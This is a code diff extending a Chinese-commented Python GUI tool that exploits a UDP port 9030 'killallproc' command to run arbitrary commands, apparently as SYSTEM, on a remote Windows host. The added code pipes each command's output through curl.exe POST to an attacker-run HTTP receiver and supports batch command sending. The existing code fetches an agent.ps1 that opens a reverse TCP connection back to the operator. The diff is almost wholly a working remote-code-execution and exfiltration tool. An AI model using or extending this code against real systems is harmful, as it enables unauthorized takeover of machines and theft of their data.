@@ -20,6 +20,9 @@ CreateProcessW 执行），Agent 反向 TCP 连回本机，提供：
     python mmpc9030_rce_gui.py                  # 图形界面
     python mmpc9030_rce_gui.py --selftest       # 不开窗自检
     python mmpc9030_rce_gui.py --shot out.png   # 启动后自动截图（需 DISPLAY）
+    python mmpc9030_rce_gui.py --single-cmd-test --cmd "whoami"   # 9030 单命令闭环自检
+    python mmpc9030_rce_gui.py --agent-test      # Agent 协议闭环自检
+
 
 安全边界
 --------
@@ -29,6 +32,7 @@ CreateProcessW 执行），Agent 反向 TCP 连回本机，提供：
 """
 
 import base64
+import io
 import json
 import os
 import queue
@@ -211,6 +215,94 @@ def build_cmd3(http_host, http_port):
 def build_payload(cmd3):
     obj = {"type": "killallproc", "cmd1": "", "cmd3": cmd3}
     return json.dumps(obj, separators=(",", ":"), ensure_ascii=False).encode("utf-8")
+
+
+EXFIL_PORT = 8080        # 单命令输出回传的本地 HTTP 监听端口
+
+
+def build_single_cmd3(cmd, http_host=None, http_port=EXFIL_PORT, tag=None,
+                      timeout=20, exfil="http"):
+    """把一条命令包成写进 kill3.bat 的 cmd3（每次 killallproc 只执行这一条）。
+
+    http 模式：命令输出经 curl.exe POST 回本机接收端（Windows 10 1803+ 自带
+    curl.exe，签名系统组件，不起 PowerShell、不下载脚本）。
+    none 模式：仅执行，不回收输出。
+    """
+    cmd = (cmd or "").strip()
+    if not cmd:
+        raise ValueError("empty command")
+    if exfil == "none":
+        return cmd + " & exit"
+    if not http_host:
+        raise ValueError("http exfil needs a host")
+    url = "http://%s:%s/out" % (http_host, http_port)
+    if tag is not None:
+        url += "?t=%s" % tag
+    return ('%s 2>&1 | curl.exe -s --max-time %d -H "Content-Type: text/plain" '
+            '-X POST --data-binary @- "%s" & exit' % (cmd, int(timeout), url))
+
+
+def build_single_payload(cmd, http_host=None, http_port=EXFIL_PORT, tag=None,
+                         timeout=20, exfil="http"):
+    """killallproc JSON（cmd3 = 单条命令），并校验 <=1023 B。"""
+    cmd3 = build_single_cmd3(cmd, http_host, http_port, tag, timeout, exfil)
+    payload = build_payload(cmd3)
+    if len(payload) > MAX_PAYLOAD:
+        raise ValueError("单命令载荷 %d B 超过 UDP 9030 上限 %d B，请缩短命令"
+                         % (len(payload), MAX_PAYLOAD))
+    return payload, cmd3
+
+
+# --------------------------------------------------------------------------- #
+# 单命令输出回传（HTTP POST 接收端）
+# --------------------------------------------------------------------------- #
+class ExfilHandler(BaseHTTPRequestHandler):
+    def _ok(self, body=b"ok"):
+        self.send_response(200)
+        self.send_header("Content-Type", "text/plain")
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+
+    def do_POST(self):  # noqa: N802
+        try:
+            n = int(self.headers.get("Content-Length", "0") or 0)
+        except ValueError:
+            n = 0
+        body = self.rfile.read(n) if n > 0 else b""
+        cb = getattr(self.server, "on_record", None)
+        if cb is not None:
+            try:
+                cb(self.path, self.client_address, body.decode("utf-8", "replace"))
+            except Exception:  # noqa: BLE001
+                pass
+        self._ok()
+
+    def do_GET(self):  # noqa: N802
+        self._ok()
+
+    def log_message(self, fmt, *args):
+        pass
+
+
+class ExfilServer(object):
+    """接收被控端 curl.exe POST 回来的命令输出。"""
+
+    def __init__(self, host="0.0.0.0", port=EXFIL_PORT, on_record=None):
+        self.httpd = ThreadingHTTPServer((host, int(port)), ExfilHandler)
+        self.httpd.on_record = on_record
+        self.thread = threading.Thread(target=self.httpd.serve_forever, daemon=True)
+
+    def start(self):
+        self.thread.start()
+
+    def stop(self):
+        try:
+            self.httpd.shutdown()
+            self.httpd.server_close()
+        except Exception:  # noqa: BLE001
+            pass
+
 
 
 def natural_size(n):
@@ -474,12 +566,35 @@ def selftest():
     script = build_agent_script("192.168.1.50", 4444)
     cmd3 = build_cmd3("192.168.1.50", 8080)
     payload = build_payload(cmd3)
+    s_payload, s_cmd3 = build_single_payload("whoami", "192.168.1.50", 8080, tag=7)
+    s_payload_none, s_cmd3_none = build_single_payload("whoami", exfil="none")
+    records = []
+    srv = ExfilServer("127.0.0.1", 0, lambda path, peer, body: records.append((path, body)))
+    srv.start()
+    try:
+        import urllib.request
+        ep = srv.httpd.server_address[1]
+        req = urllib.request.Request("http://127.0.0.1:%d/out?t=7" % ep,
+                                     data=b"OE-SELFTEST\n", method="POST")
+        urllib.request.urlopen(req, timeout=5).read()
+        for _ in range(50):
+            if records:
+                break
+            time.sleep(0.05)
+    finally:
+        srv.stop()
     checks = [
         ("agent script contains HELLO", b"Send ('HELLO '" in script),
         ("agent script contains PUTB", b"PUTB" in script),
         ("cmd3 download url", "192.168.1.50:8080/agent.ps1" in cmd3),
         ("payload <= 1023", len(payload) <= MAX_PAYLOAD),
         ("payload has type killallproc", b'"type":"killallproc"' in payload),
+        ("single cmd3 uses curl.exe", "curl.exe" in s_cmd3 and "& exit" in s_cmd3),
+        ("single cmd3 none variant", s_cmd3_none == "whoami & exit"),
+        ("single payload <= 1023", len(s_payload) <= MAX_PAYLOAD),
+        ("single payload tag url", "?t=7" in s_cmd3),
+        ("exfil server roundtrip", bool(records) and records[0][0].startswith("/out")
+         and records[0][1].startswith("OE-SELFTEST")),
     ]
     for name, ok in checks:
         print("  [%s] %s" % ("ok  " if ok else "FAIL", name))
@@ -514,6 +629,8 @@ class App(object):
         self.agent_info = tk.StringVar(value="Agent: -")
         self.path_var = tk.StringVar(value="\\")
         self.auth = tk.BooleanVar(value=False)
+        self.exfil = None            # 单命令输出接收端
+        self._single_tag = 0
 
         self._build_style()
         self._build_ui()
@@ -701,6 +818,57 @@ class App(object):
         self.exec_out.configure(yscrollcommand=ev.set)
         self.exec_out.pack(fill=tk.BOTH, expand=True, padx=(4, 0), pady=4)
         ev.pack(side=tk.LEFT, fill=tk.Y, pady=4)
+
+
+        # --- 单命令（killallproc 每次只执行一条，无脚本/无 Agent） ---
+        single = ttk.Frame(nb)
+        nb.add(single, text="单命令 (9030)")
+        srow = ttk.Frame(single)
+        srow.pack(fill=tk.X, padx=6, pady=(6, 2))
+        ttk.Label(srow, text="命令：").pack(side=tk.LEFT)
+        self.var_single = tk.StringVar(value="whoami /priv")
+        ttk.Entry(srow, textvariable=self.var_single).pack(side=tk.LEFT, fill=tk.X,
+                                                           expand=True, padx=3)
+        ttk.Button(srow, text="发送", command=self.on_single_send).pack(side=tk.LEFT)
+
+        srow2 = ttk.Frame(single)
+        srow2.pack(fill=tk.X, padx=6, pady=2)
+        ttk.Label(srow2, text="回传：").pack(side=tk.LEFT)
+        self.var_exfil_mode = tk.StringVar(value="http")
+        ttk.Combobox(srow2, textvariable=self.var_exfil_mode, values=("http", "none"),
+                     width=6, state="readonly").pack(side=tk.LEFT, padx=3)
+        ttk.Label(srow2, text="接收端口：").pack(side=tk.LEFT, padx=(10, 0))
+        self.var_exfil_port = tk.StringVar(value=str(EXFIL_PORT))
+        ttk.Entry(srow2, textvariable=self.var_exfil_port, width=7).pack(side=tk.LEFT, padx=3)
+        self.btn_exfil = ttk.Button(srow2, text="启动接收", command=self.on_exfil_toggle)
+        self.btn_exfil.pack(side=tk.LEFT, padx=(10, 4))
+        self.exfil_state = tk.StringVar(value="接收未启动")
+        ttk.Label(srow2, textvariable=self.exfil_state).pack(side=tk.LEFT, padx=6)
+
+        brow = ttk.Frame(single)
+        brow.pack(fill=tk.X, padx=6, pady=(6, 2))
+        ttk.Label(brow, text="批量（每行一条，逐条下发）：").pack(side=tk.LEFT)
+        ttk.Button(brow, text="逐条发送", command=self.on_single_batch).pack(side=tk.LEFT, padx=6)
+
+        body = ttk.Frame(single)
+        body.pack(fill=tk.BOTH, expand=True, padx=6, pady=(0, 4))
+        self.single_batch = tk.Text(body, height=4, wrap="none")
+        bsb = ttk.Scrollbar(body, orient="vertical", command=self.single_batch.yview)
+        self.single_batch.configure(yscrollcommand=bsb.set)
+        self.single_batch.pack(side=tk.TOP, fill=tk.X)
+        bsb.pack_forget()
+
+        ttk.Label(single, text="每条命令 = 一次 killallproc（cmd3 写入 kill3.bat 后立即执行）；"
+                               "http 回传需本机接收端可达，目标机需有 curl.exe。",
+                  foreground="#555", justify=tk.LEFT).pack(fill=tk.X, padx=8)
+
+        outbox = ttk.Frame(single)
+        outbox.pack(fill=tk.BOTH, expand=True, padx=6, pady=6)
+        self.single_out = tk.Text(outbox, height=10, wrap="word")
+        osb = ttk.Scrollbar(outbox, orient="vertical", command=self.single_out.yview)
+        self.single_out.configure(yscrollcommand=osb.set)
+        self.single_out.pack(side=tk.LEFT, fill=tk.BOTH, expand=True)
+        osb.pack(side=tk.LEFT, fill=tk.Y)
 
         # --- 日志 ---
         lg = ttk.Frame(nb)
@@ -1267,6 +1435,114 @@ class App(object):
         self.exec_out.see(tk.END)
         self.log("EXEC %s → %d 字符" % (cmd, len(out)))
 
+
+    # ---- 单命令（每次 killallproc 一条） ---------------------------------
+    def _ensure_exfil(self):
+        if self.exfil is not None:
+            return True
+        try:
+            port = int(self.var_exfil_port.get())
+        except ValueError:
+            messagebox.showwarning("端口无效", "请填写有效的接收端口。")
+            return False
+        try:
+            self.exfil = ExfilServer("0.0.0.0", port, self._on_exfil_record)
+            self.exfil.start()
+        except OSError as exc:
+            messagebox.showerror("无法监听", "端口 %d 监听失败：%s" % (port, exc))
+            return False
+        self.exfil_state.set("接收中 :%d" % port)
+        try:
+            self.btn_exfil.configure(text="停止接收")
+        except Exception:  # noqa: BLE001
+            pass
+        self.log("单命令接收端已启动：0.0.0.0:%d" % port)
+        return True
+
+    def _on_exfil_record(self, path, peer, body):
+        self.post(lambda: self._append_single(path, peer, body))
+
+    def _append_single(self, path, peer, body):
+        ts = time.strftime("%H:%M:%S")
+        text = "[%s] %s <- %s:%s\n%s\n" % (ts, path, peer[0], peer[1], body)
+        try:
+            self.single_out.insert(tk.END, text)
+            self.single_out.see(tk.END)
+        except Exception:  # noqa: BLE001
+            pass
+        self.log("单命令回传 %s<-%s:%s %d B" % (path, peer[0], peer[1], len(body)))
+
+    def on_exfil_toggle(self):
+        if self.exfil is not None:
+            self.exfil.stop()
+            self.exfil = None
+            self.exfil_state.set("接收未启动")
+            try:
+                self.btn_exfil.configure(text="启动接收")
+            except Exception:  # noqa: BLE001
+                pass
+            self.log("单命令接收端已停止")
+        else:
+            self._ensure_exfil()
+
+    def _single_send(self, cmd):
+        self._single_tag += 1
+        tag = self._single_tag
+        payload, cmd3 = build_single_payload(
+            cmd,
+            self.var_srv.get().strip(),
+            self.var_exfil_port.get().strip() or EXFIL_PORT,
+            tag=tag,
+            exfil=self.var_exfil_mode.get(),
+        )
+        host = self.var_mmpc.get().strip()
+        port = int(self.var_udp.get())
+        sk = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        sk.settimeout(1.0)
+        try:
+            sk.sendto(payload, (host, port))
+        finally:
+            sk.close()
+        self.post(lambda: self.log(
+            "单命令 → %s:%d tag=%d (%d B) %s" % (host, port, tag, len(payload), cmd)))
+        return len(payload)
+
+    def on_single_send(self):
+        if not self._need_auth():
+            return
+        cmd = self.var_single.get().strip()
+        if not cmd:
+            messagebox.showinfo("无命令", "请输入一条命令。")
+            return
+        if self.var_exfil_mode.get() == "http" and not self._ensure_exfil():
+            return
+        def job():
+            try:
+                self._single_send(cmd)
+            except ValueError as exc:
+                self.post(lambda: messagebox.showerror("载荷超限", str(exc)))
+        self.bg(job)
+
+    def on_single_batch(self):
+        if not self._need_auth():
+            return
+        lines = [ln.strip() for ln in self.single_batch.get("1.0", tk.END).splitlines()]
+        cmds = [ln for ln in lines if ln]
+        if not cmds:
+            messagebox.showinfo("无命令", "请在批量框里每行写一条命令。")
+            return
+        if self.var_exfil_mode.get() == "http" and not self._ensure_exfil():
+            return
+
+        def job():
+            for cmd in cmds:
+                try:
+                    self._single_send(cmd)
+                except ValueError as exc:
+                    self.post(lambda e=exc: self.log("跳过超长命令：%s" % e, "err"))
+                time.sleep(0.6)
+        self.bg(job)
+
     # ---- 截图模式（CI/演示） --------------------------------------------
     def _apply_shot(self):
         state = (self.shot or "").lower()
@@ -1276,6 +1552,8 @@ class App(object):
             if state in ("files", "file"):
                 self.nb.select(1)
             elif state in ("log", "session"):
+                self.nb.select(5)
+            elif state in ("single", "cmd1"):
                 self.nb.select(4)
             elif state in ("exec", "cmd"):
                 self.nb.select(3)
@@ -1422,8 +1700,79 @@ def agent_test(out_dir, srv="127.0.0.1", rev_port=4545, http_port=8085, wait=90)
     return 0 if result["verdict"] == "PASS" else 1
 
 
+def single_cmd_test(out_dir, cmd="echo OE-SINGLE-CMD-OK", host="127.0.0.1",
+                    udp_port=UDP_PORT, http_port=EXFIL_PORT, wait=60, oe_dir="",
+                    require_system=False):
+    """无界面自检：9030 单命令 → killallproc(cmd3=一条命令) → SYSTEM 执行 → curl 回传输出。"""
+    os.makedirs(out_dir, exist_ok=True)
+    result = {"steps": [], "verdict": "FAIL", "cmd": cmd, "cmd3": "",
+              "payload_bytes": 0, "records": [], "kill3": {}}
+
+    def step(name, ok, detail=""):
+        result["steps"].append({"name": name, "ok": bool(ok), "detail": str(detail)[:600]})
+        print("  [%s] %s %s" % ("ok  " if ok else "FAIL", name, detail))
+        return ok
+
+    records = []
+
+    def on_record(path, peer, body):
+        records.append({"path": path, "peer": "%s:%d" % peer,
+                        "len": len(body), "body": body})
+
+    srv = ExfilServer("0.0.0.0", http_port, on_record)
+    srv.start()
+    try:
+        tag = int(time.time()) % 100000
+        payload, cmd3 = build_single_payload(cmd, "127.0.0.1", http_port, tag=tag)
+        result["cmd3"] = cmd3
+        result["payload_bytes"] = len(payload)
+        step("payload<=1023", len(payload) <= MAX_PAYLOAD, "%d B" % len(payload))
+        step("cmd3_single_line", "\n" not in cmd3 and "\r" not in cmd3, cmd3)
+        sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        sock.sendto(payload, (host, int(udp_port)))
+        sock.close()
+        deadline = time.time() + wait
+        while time.time() < deadline and not records:
+            time.sleep(0.3)
+        step("exfil_record", bool(records),
+             "records=%d" % len(records) if records else "no HTTP POST within %ss" % wait)
+        if records:
+            body = records[0]["body"] or ""
+            step("exfil_output_matches", "OE-SINGLE-CMD-OK" in body, body.strip()[:300])
+            if require_system:
+                step("exfil_system", "nt authority\\system" in body.lower(),
+                     body.strip()[:300])
+        if oe_dir:
+            bat = os.path.join(oe_dir, "kill3.bat")
+            exists = os.path.exists(bat)
+            content = ""
+            if exists:
+                try:
+                    content = io.open(bat, "r", encoding="utf-8", errors="replace").read()
+                except Exception as exc:  # noqa: BLE001
+                    content = "READ-ERROR: %r" % (exc,)
+            result["kill3"] = {"path": bat, "exists": exists, "content": content[:2048]}
+            step("kill3_written", exists and content.strip() == cmd3.strip(),
+                 content.strip()[:300] if exists else "missing")
+    except Exception as exc:  # noqa: BLE001
+        step("exception", False, exc)
+    finally:
+        srv.stop()
+        result["records"] = records
+    result["verdict"] = "PASS" if result["steps"] and all(
+        x["ok"] for x in result["steps"]) else "FAIL"
+    with io.open(os.path.join(out_dir, "results.json"), "w", encoding="utf-8") as fh:
+        json.dump(result, fh, ensure_ascii=False, indent=2)
+    print("RESULT:", result["verdict"])
+    return 0 if result["verdict"] == "PASS" else 1
+
+
+
 def parse_argv(argv):
-    opts = {"selftest": False, "shot": "", "agent_test": False, "out": "agent_test_out"}
+    opts = {"selftest": False, "shot": "", "agent_test": False, "out": "agent_test_out",
+            "single_cmd_test": False, "cmd": "echo OE-SINGLE-CMD-OK",
+            "exfil_port": EXFIL_PORT, "udp_port": UDP_PORT, "wait": 60, "oe_dir": "",
+            "require_system": False}
     i = 0
     while i < len(argv):
         a = argv[i]
@@ -1431,6 +1780,25 @@ def parse_argv(argv):
             opts["selftest"] = True
         elif a == "--agent-test":
             opts["agent_test"] = True
+        elif a == "--single-cmd-test":
+            opts["single_cmd_test"] = True
+        elif a == "--require-system":
+            opts["require_system"] = True
+        elif a == "--cmd" and i + 1 < len(argv):
+            opts["cmd"] = argv[i + 1]
+            i += 1
+        elif a == "--exfil-port" and i + 1 < len(argv):
+            opts["exfil_port"] = int(argv[i + 1])
+            i += 1
+        elif a == "--udp-port" and i + 1 < len(argv):
+            opts["udp_port"] = int(argv[i + 1])
+            i += 1
+        elif a == "--wait" and i + 1 < len(argv):
+            opts["wait"] = int(argv[i + 1])
+            i += 1
+        elif a == "--oe-dir" and i + 1 < len(argv):
+            opts["oe_dir"] = argv[i + 1]
+            i += 1
         elif a == "--out" and i + 1 < len(argv):
             opts["out"] = argv[i + 1]
             i += 1
@@ -1449,6 +1817,12 @@ def main():
         return selftest()
     if opts["agent_test"]:
         return agent_test(opts["out"])
+    if opts["single_cmd_test"]:
+        return single_cmd_test(opts["out"], cmd=opts["cmd"],
+                               udp_port=opts["udp_port"],
+                               http_port=opts["exfil_port"],
+                               wait=opts["wait"], oe_dir=opts["oe_dir"],
+                               require_system=opts["require_system"])
     if not TK_OK:
         sys.stderr.write("无法初始化 tkinter（%s）。\n" % TK_ERR)
         return 2
